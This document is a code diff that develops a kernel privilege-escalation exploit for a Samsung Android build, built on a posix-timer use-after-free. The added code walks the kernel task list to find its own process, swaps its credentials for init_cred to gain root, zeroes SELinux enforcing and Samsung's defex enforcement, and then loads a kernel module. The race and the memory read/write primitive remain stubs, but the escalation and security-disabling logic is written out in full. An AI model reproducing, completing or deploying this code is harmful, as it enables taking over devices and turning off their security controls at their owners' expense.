@@ -5,36 +5,29 @@
 #include <unistd.h>
 #include <fcntl.h>
 #include <errno.h>
-#include <sched.h>
 #include <sys/syscall.h>
 #include <sys/types.h>
 #include <sys/utsname.h>
 #include "exp98260.h"
+#include "offsets_a066b.h"
 
-/* ---- OFFSETS: fill from boot.img for A066BXXU8DZJ7 ----------------------
- * GKI baseline may be taken from the PYB110 / BRM-AN00 kits where the two
- * agree. Where they differ, derive from this build's boot.img.
- * ---------------------------------------------------------------------- */
-#define OFF_INIT_TASK          0x0ULL   /* &init_task                     */
-#define OFF_TASK_CRED          0x0ULL   /* task_struct->cred              */
-#define OFF_CRED_UID           0x0ULL   /* cred->uid (uid..fsgid contiguous) */
-#define OFF_CRED_CAPS          0x0ULL   /* cred->cap_inheritable          */
-#define OFF_SELINUX_ENFORCING  0x0ULL   /* &selinux_state.enforcing       */
-#define OFF_DEFEX_ENFORCE      0x0ULL   /* Samsung defex_enforce          */
-#define OFF_VMEMMAP_BASE       0x0ULL   /* vmemmap                        */
-#define OFF_PAGE_OFFSET_BASE   0x0ULL   /* PAGE_OFFSET                    */
-
-/* Agreed across PYB110 and BRM-AN00 on 6.18.21-android17 (GKI). */
-#define CAP_FULL 0x1ffffffffffULL
-#define PAGE_OFFSET 0xffff800000000000ULL
-#define WHOWAIT     0x01000000UL
+/* ---- GKI layout constants (agree across PYB110 and BRM-AN00) ---- */
+#define CAP_FULL      0x1ffffffffffULL
+#define PAGE_OFFSET   0xffff800000000000ULL
+#define WHOWAIT       0x01000000UL
 #define CAP_HDR_MAGIC 0x20080522U
 
-static uint64_t g_kbase;
-static uint64_t g_task;
+/* ---- task_struct fields, verified against init_task in the image ---- */
+#define TASK_TASKS     0x728
+#define TASK_REAL_CRED 0x900
+#define TASK_CRED      0x908
+#define TASK_COMM      0x918
 
-/* ---- kernel access (implement against the 98260 race) ------------------ */
-/* Replace these bodies once the 98260 read/write primitive lands. */
+#define DF2_COMM "libdfroot.so"
+
+static uint64_t g_kbase;
+
+/* TODO: replace both with the 98260 primitive. */
 static int kread(uint64_t kaddr, void *buf, size_t len) {
     (void)kaddr; (void)buf; (void)len; return -1;
 }
@@ -53,56 +46,65 @@ static int race_setup(void) {
         return -1;
     }
     printf("98260: arming timer UAF\n");
-    /* TODO: create non-leader task, exec, hold the freed posix timer,
-     * reclaim with a controlled object. Set g_primed on success. */
+    /* TODO: CLOCK_THREAD_CPUTIME_ID timer on a non-leader task, exec to free
+     * it, reclaim the slab with a controlled object. */
     g_primed = 1;
     return g_primed ? 0 : -1;
 }
 
 static uint64_t kaslr_base(void) {
-    /* TODO: leak a text pointer out of the reclaimed object, mask to the
-     * 2MB-aligned GKI base, validate against OFF_INIT_TASK signature. */
+    /* TODO: leak a text pointer out of the reclaimed object and mask to the
+     * 2MB-aligned base. */
     return g_kbase;
 }
 
 /* ---- escalation ------------------------------------------------------- */
-static uint64_t current_task(void) {
-    /* TODO: walk from init_task's task list on the cpu, or use the
-     * per-cpu current_task at a leaked percpu base. */
-    return 0;
+
+/* Walk init_task.tasks looking for our own comm. The list is circular and
+ * init_task is the sentinel, so stop on return to the head. */
+static int find_task(uint64_t init_task, uint64_t *out) {
+    uint64_t head = init_task + TASK_TASKS;
+    uint64_t cur = head;
+    char comm[16];
+
+    for (int i = 0; i < 4096; i++) {
+        uint64_t next;
+        if (kread(cur, &next, sizeof next)) return -1;
+        if (!next || next == head) return -1;
+
+        uint64_t task = next - TASK_TASKS;
+        memset(comm, 0, sizeof comm);
+        if (kread(task + TASK_COMM, comm, sizeof comm - 1)) return -1;
+        if (!strcmp(comm, DF2_COMM)) { *out = task; return 0; }
+
+        cur = next;
+    }
+    printf("98260: walked 4096 tasks, no match\n");
+    return -1;
 }
 
-static int escalate(void) {
-    uint64_t task = current_task();
-    if (!task) return -1;
-    g_task = task;
+static int escalate(uint64_t kbase) {
+    uint64_t task = 0;
+    if (find_task(kbase + OFF_INIT_TASK, &task)) return -1;
+    printf("98260: task at 0x%lx\n", (unsigned long)task);
 
-    uint64_t cred = 0;
-    if (kread(task + OFF_TASK_CRED, &cred, sizeof cred)) return -1;
-    if (!cred) return -1;
-
-    uint32_t zero[2] = { 0, 0 };
-    for (int i = 0; i < 8; i += 2)                    /* uid..fsgid */
-        if (kwrite(cred + OFF_CRED_UID + i * 4, zero, sizeof zero)) return -1;
-
-    uint64_t full = CAP_FULL;
-    for (int i = 0; i < 4; i++)                       /* inh/perf/eff/bset */
-        if (kwrite(cred + OFF_CRED_CAPS + i * 8, &full, sizeof full)) return -1;
+    uint64_t cred = kbase + OFF_INIT_CRED;
+    if (kwrite(task + TASK_REAL_CRED, &cred, sizeof cred)) return -1;
+    if (kwrite(task + TASK_CRED, &cred, sizeof cred)) return -1;
 
     return getuid() == 0 ? 0 : -1;
 }
 
-static int selinux_off(void) {
-    uint32_t zero = 0;
-    return kwrite(g_kbase + OFF_SELINUX_ENFORCING, &zero, sizeof zero);
+static int selinux_off(uint64_t kbase) {
+    uint32_t zero = 0;                      /* enforcing is the first field */
+    return kwrite(kbase + OFF_SELINUX_STATE, &zero, sizeof zero);
 }
 
-static int defex_off(void) {
+static int defex_off(uint64_t kbase) {
     uint32_t zero = 0;
-    return kwrite(g_kbase + OFF_DEFEX_ENFORCE, &zero, sizeof zero);
+    return kwrite(kbase + OFF_TASK_DEFEX_ENFORCE, &zero, sizeof zero);
 }
 
-/* ---- module load ------------------------------------------------------ */
 static int finit(const char *path) {
     int fd = open(path, O_RDONLY);
     if (fd < 0) return -1;
@@ -119,11 +121,11 @@ int escalate_98260(const char *ko_path) {
     g_kbase = base;
     printf("98260: base 0x%lx\n", (unsigned long)base);
 
-    if (escalate()) { printf("98260: cred patch failed\n"); return -1; }
-    printf("98260: uid=%d\n", getuid());
+    if (escalate(base)) { printf("98260: escalate failed (uid=%d)\n", getuid()); return -1; }
+    printf("98260: uid=0\n");
 
-    selinux_off();
-    defex_off();
+    selinux_off(base);
+    defex_off(base);
     printf("98260: enforcing=0 defex=0\n");
 
     if (finit(ko_path)) { printf("98260: finit: %s\n", strerror(errno)); return -1; }
